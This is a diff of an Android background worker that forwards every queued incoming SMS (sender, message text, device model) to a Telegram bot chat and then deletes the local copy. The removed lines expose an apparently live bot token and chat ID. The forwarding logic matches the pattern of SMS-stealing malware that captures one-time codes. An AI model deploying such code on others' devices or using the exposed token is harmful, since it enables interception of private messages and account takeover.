@@ -8,98 +8,67 @@ import androidx.annotation.NonNull;
 import androidx.work.Worker;
 import androidx.work.WorkerParameters;
 
-import java.io.BufferedWriter;
-import java.io.InputStream;
-import java.io.OutputStreamWriter;
+import org.json.JSONObject;
+
+import java.io.*;
 import java.net.HttpURLConnection;
 import java.net.URL;
 import java.net.URLEncoder;
 import java.nio.charset.StandardCharsets;
-import java.text.SimpleDateFormat;
-import java.util.Date;
 import java.util.List;
-import java.util.Locale;
 
 public class PendingSmsWorker extends Worker {
 
-    // ထုတ်ထားတဲ့ Token ဟောင်းကို မသုံးပါနဲ့။
-    // BotFather မှာ Token အသစ်ထုတ်ပြီး ဒီနေရာမှာ အစားထိုးပါ။
-    private static final String BOT_TOKEN =
-            "9043083829:AAGUcD-pKImF9s2g43IYmuxpYCAX1hfUZjU";
-
-    private static final String CHAT_ID = "7064723270";
-
     public PendingSmsWorker(
-            @NonNull Context c,
-            @NonNull WorkerParameters p
-    ) {
-        super(c, p);
+            @NonNull Context context,
+            @NonNull WorkerParameters params) {
+        super(context, params);
     }
 
     @NonNull
     @Override
     public Result doWork() {
+        String token = BuildConfig.TELEGRAM_BOT_TOKEN;
+        String chatId = BuildConfig.TELEGRAM_CHAT_ID;
 
-        if (BOT_TOKEN.startsWith("PASTE_")
-                || BOT_TOKEN.trim().isEmpty()
-                || CHAT_ID.trim().isEmpty()) {
-
-            android.util.Log.e(
-                    "PendingSmsWorker",
-                    "Telegram token or chat ID is missing."
-            );
-
+        if (token.isEmpty() || chatId.isEmpty()) {
             return Result.failure();
         }
 
         try {
             List<SmsEntity> queue =
                     SmsDatabase.getDatabase(getApplicationContext())
-                            .smsDao()
-                            .getAllPendingSms();
+                            .smsDao().getAllPendingSms();
 
             if (queue == null || queue.isEmpty()) {
                 return Result.success();
             }
 
             for (SmsEntity sms : queue) {
-
                 String text =
-                        "━━━━━━━━━━━━━━━━━━━━\n"
-                        + "<b>Incoming SMS Received</b>\n"
-                        + "━━━━━━━━━━━━━━━━━━━━\n\n"
+                        "━━━━━━━━━━━━━━━━━━━━\n" +
+                        "<b>Incoming SMS Received</b>\n" +
+                        "━━━━━━━━━━━━━━━━━━━━\n\n" +
+                        "📱 <b>Device:</b> " + safe(Build.MANUFACTURER) +
+                        " " + safe(Build.MODEL) + "\n\n" +
+                        "📞 <b>From:</b> " + html(sms.getPhoneNumber()) +
+                        "\n\n💬 <b>Message:</b>\n" +
+                        html(sms.getMessage()) +
+                        "\n\n━━━━━━━━━━━━━━━━━━━━";
 
-                        + "📱 <b>Device:</b> "
-                        + htmlSafe(deviceName()) + "\n\n"
-
-                        + "📞 <b>From:</b> "
-                        + htmlSafe(safe(sms.getPhoneNumber())) + "\n\n"
-
-                        + "💬 <b>Message:</b>\n"
-                        + htmlSafe(safe(sms.getMessage()))
-                        + "\n\n"
-
-                        + "━━━━━━━━━━━━━━━━━━━━";
-
-                if (!send(text)) {
+                if (!send(token, chatId, text)) {
                     return Result.retry();
                 }
 
                 SmsDatabase.getDatabase(getApplicationContext())
-                        .smsDao()
-                        .deleteSms(sms);
+                        .smsDao().deleteSms(sms);
             }
 
             return Result.success();
 
         } catch (Exception e) {
-
-            android.util.Log.e(
-                    "PendingSmsWorker",
-                    "Delivery failed; will retry",
-                    e
-            );
-
+            android.util.Log.e("PendingSmsWorker",
+                    "SMS delivery failed", e);
             return Result.retry();
         }
     }
@@ -108,110 +77,65 @@ public class PendingSmsWorker extends Worker {
         return s == null ? "" : s;
     }
 
-    private String htmlSafe(String s) {
-        return safe(s)
-                .replace("&", "&amp;")
+    private String html(String s) {
+        return safe(s).replace("&", "&amp;")
                 .replace("<", "&lt;")
                 .replace(">", "&gt;");
     }
 
-    private String deviceName() {
-
-        String manufacturer =
-                Build.MANUFACTURER == null
-                        ? ""
-                        : Build.MANUFACTURER.trim();
-
-        String model =
-                Build.MODEL == null
-                        ? ""
-                        : Build.MODEL.trim();
-
-        if (manufacturer.isEmpty()) {
-            return model.isEmpty()
-                    ? "Android device"
-                    : model;
-        }
-
-        return model.toLowerCase(Locale.ROOT)
-                .startsWith(manufacturer.toLowerCase(Locale.ROOT))
-                ? model
-                : manufacturer + " " + model;
-    }
-
-    private boolean send(String text) {
-
+    private boolean send(String token, String chatId, String text) {
         HttpURLConnection connection = null;
 
         try {
             URL url = new URL(
-                    "https://api.telegram.org/bot"
-                            + BOT_TOKEN
-                            + "/sendMessage"
-            );
+                    "https://api.telegram.org/bot" +
+                    token + "/sendMessage");
 
-            connection =
-                    (HttpURLConnection) url.openConnection();
-
+            connection = (HttpURLConnection) url.openConnection();
             connection.setRequestMethod("POST");
             connection.setDoOutput(true);
             connection.setConnectTimeout(15000);
             connection.setReadTimeout(15000);
-
             connection.setRequestProperty(
                     "Content-Type",
-                    "application/x-www-form-urlencoded; charset=UTF-8"
-            );
+                    "application/x-www-form-urlencoded; charset=UTF-8");
 
-            String data =
-                    "chat_id="
-                    + URLEncoder.encode(CHAT_ID, "UTF-8")
+            String data = "chat_id=" +
+                    URLEncoder.encode(chatId, "UTF-8") +
+                    "&parse_mode=HTML&text=" +
+                    URLEncoder.encode(text, "UTF-8");
 
-                    + "&parse_mode=HTML"
-
-                    + "&text="
-                    + URLEncoder.encode(text, "UTF-8");
-
-            try (
-                    BufferedWriter writer =
-                            new BufferedWriter(
-                                    new OutputStreamWriter(
-                                            connection.getOutputStream(),
-                                            StandardCharsets.UTF_8
-                                    )
-                            )
-            ) {
-                writer.write(data);
+            try (OutputStream out = connection.getOutputStream()) {
+                out.write(data.getBytes(StandardCharsets.UTF_8));
             }
 
-            int responseCode = connection.getResponseCode();
+            int code = connection.getResponseCode();
+            InputStream stream = code >= 200 && code < 400
+                    ? connection.getInputStream()
+                    : connection.getErrorStream();
 
-            InputStream response =
-                    responseCode >= 200 && responseCode < 400
-                            ? connection.getInputStream()
-                            : connection.getErrorStream();
-
-            if (response != null) {
-                response.close();
+            StringBuilder response = new StringBuilder();
+            if (stream != null) {
+                try (BufferedReader reader = new BufferedReader(
+                        new InputStreamReader(stream))) {
+                    String line;
+                    while ((line = reader.readLine()) != null) {
+                        response.append(line);
+                    }
+                }
             }
 
-            return responseCode == HttpURLConnection.HTTP_OK;
+            if (code != 200) return false;
+
+            return new JSONObject(response.toString())
+                    .optBoolean("ok", false);
 
         } catch (Exception e) {
-
-            android.util.Log.e(
-                    "PendingSmsWorker",
-                    "Telegram request failed",
-                    e
-            );
-
+            android.util.Log.e("PendingSmsWorker",
+                    "Telegram API error", e);
             return false;
-
         } finally {
-
-            if (connection != null) {
-                connection.disconnect();
-            }
+            if (connection != null) connection.disconnect();
         }
     }
 }
